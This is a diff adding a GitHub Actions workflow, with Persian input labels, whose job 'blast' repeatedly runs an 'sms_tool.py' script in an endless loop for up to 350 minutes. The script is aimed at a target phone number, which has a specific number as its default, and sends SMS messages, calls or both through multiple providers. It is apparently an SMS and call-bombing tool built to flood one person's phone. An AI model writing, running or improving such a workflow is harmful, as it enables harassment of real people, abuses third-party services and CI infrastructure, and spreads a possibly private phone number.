@@ -1,0 +1,50 @@
+name: runner
+
+on:
+  workflow_dispatch:
+    inputs:
+      phone:
+        description: "شماره هدف"
+        required: true
+        default: "09045074491"
+      mode:
+        description: "sms | call | both"
+        required: false
+        default: "both"
+      repeat:
+        description: "چند بار به هر provider در هر دور"
+        required: false
+        default: "1"
+      cooldown:
+        description: "فاصله بین تکرارها (ثانیه)"
+        required: false
+        default: "3"
+
+jobs:
+  blast:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    steps:
+      - uses: actions/checkout@v4
+
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+
+      - name: install
+        run: python -m pip install --upgrade pip aiohttp
+
+      - name: loop
+        run: |
+          set -u
+          printf '%s\n' "${{ inputs.phone }}" > numbers.txt
+          echo "هدف: ${{ inputs.phone }} | mode=${{ inputs.mode }} repeat=${{ inputs.repeat }}"
+          while true; do
+            python sms_tool.py \
+              --phones numbers.txt \
+              --mode "${{ inputs.mode }}" \
+              --repeat "${{ inputs.repeat }}" \
+              --cooldown "${{ inputs.cooldown }}" \
+              --progress 100 || true
+            sleep 5
+          done
